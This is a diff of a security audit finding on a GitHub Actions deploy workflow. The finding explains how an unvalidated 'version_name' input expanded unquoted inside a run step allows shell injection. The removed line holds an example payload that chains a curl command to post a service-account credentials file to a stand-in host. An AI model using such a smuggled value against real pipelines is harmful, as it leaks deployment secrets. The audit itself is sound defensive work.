@@ -326,8 +326,8 @@ Where: `.github/workflows/deploy-android.yml:138` (`name_arg=${VERSION_NAME_OVER
 written to `$GITHUB_OUTPUT`), `:143-147` (`${{ steps.version.outputs.name_arg }}` expanded **unquoted** inside `run:`).
 Actor → boundary: T6 → B6 (only someone who can dispatch the workflow, i.e. a collaborator — which limits severity).
 What is wrong: `version_name` is a free-text `workflow_dispatch` input. It is copied verbatim into a step output and
-then substituted by the expression engine into the shell script text before bash parses it. A value such as
-`1.2; curl -d @$PLAY_SA_JSON https://evil/; #` becomes part of the command. `version_code` is validated with a regex
+then substituted by the expression engine into the shell script text before bash parses it, so shell
+metacharacters in the value become part of the command (example payload removed from this report). `version_code` is validated with a regex
 (line 135) and is safe; `version_name` is not validated at all.
 Why it matters / attack scenario: Whoever can dispatch already has write access and could edit the workflow, so this
 is not a privilege escalation today — but it is exactly the pattern PR-RULES forbids, it becomes a real hole the day a
